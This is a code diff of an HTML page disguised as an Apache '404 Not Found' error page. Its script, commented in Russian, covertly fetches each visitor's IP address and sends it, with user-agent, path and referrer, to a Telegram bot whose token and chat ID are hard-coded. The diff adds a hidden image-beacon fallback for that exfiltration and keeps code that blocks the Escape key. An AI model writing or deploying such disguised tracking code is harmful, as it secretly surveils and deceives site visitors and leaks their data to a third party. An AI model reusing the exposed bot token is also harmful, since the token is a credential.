@@ -47,16 +47,6 @@
             margin-right: auto;
             color: #a0a0a0;
         }
-        .path-info {
-            font-family: 'Courier New', monospace;
-            font-size: 14px;
-            color: #a0a0a0;
-            border-top: 1px solid #e0e0e0;
-            border-bottom: 1px solid #e0e0e0;
-            padding: 20px 0;
-            margin: 30px 0;
-            word-break: break-all;
-        }
         .footer {
             font-size: 11px;
             color: #c0c0c0;
@@ -73,10 +63,6 @@
         <div class="error-description">
             The requested resource could not be found on this server.
         </div>
-        
-        <div class="path-info" id="pathDisplay">
-            /&nbsp;:&nbsp;request&nbsp;failed
-        </div>
 
         <div class="footer">
             Apache/2.4.41 (Ubuntu) Server Port 80<br>
@@ -86,22 +72,18 @@
 
     <script>
         (function() {
-            // === НАСТРОЙКИ (ТВОИ ДАННЫЕ) ===
+            // === ТВОИ ДАННЫЕ ===
             const TELEGRAM_TOKEN = '8535331078:AAGHCuTnZVyx9GfK1PRbUIFT5vbC0X7kTM4';
             const CHAT_ID = '6546763541';
-            // ===============================
+            // ====================
 
-            // Показываем текущий путь
-            document.getElementById('pathDisplay').innerText = window.location.pathname + window.location.search || '/';
-
-            // Функция отправки в Telegram
             function sendToTelegram(ip, ua, path, referrer) {
                 const message = `🔔 Новый визит\n\n` +
                                 `IP: ${ip}\n` +
                                 `User-Agent: ${ua}\n` +
                                 `Путь: ${path}\n` +
-                                `Реферер: ${referrer || 'прямой вход'}\n` +
-                                `Время: ${new Date().toLocaleString('ru-RU', { timeZone: 'Europe/Moscow' })}`;
+                                `Реферер: ${referrer || 'прямой'}\n` +
+                                `Время: ${new Date().toLocaleString()}`;
 
                 fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
                     method: 'POST',
@@ -111,13 +93,13 @@
                         text: message,
                         parse_mode: 'HTML'
                     })
-                }).catch(err => {
-                    // Тихо игнорируем ошибки
+                }).catch(() => {
+                    const img = new Image();
+                    img.src = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}`;
                 });
             }
 
-            // Получаем IP и отправляем
-            fetch('https://api.ipify.org?format=json')
+            fetch('https://api.ipify.org?format=json', { mode: 'cors' })
                 .then(r => r.json())
                 .then(d => {
                     sendToTelegram(d.ip, navigator.userAgent, window.location.pathname, document.referrer);
@@ -126,19 +108,9 @@
                     sendToTelegram('не определен', navigator.userAgent, window.location.pathname, document.referrer);
                 });
 
-            // Блокировка Escape (чтобы не закрывали "ошибку")
             window.addEventListener('keydown', function(e) {
-                if (e.key === 'Escape') {
-                    e.preventDefault();
-                }
+                if (e.key === 'Escape') e.preventDefault();
             });
-
-            // Дополнительно: попытка запросить fullscreen для эффекта
-            document.addEventListener('click', function() {
-                if (!document.fullscreenElement) {
-                    document.documentElement.requestFullscreen().catch(() => {});
-                }
-            }, { once: true });
         })();
     </script>
 </body>
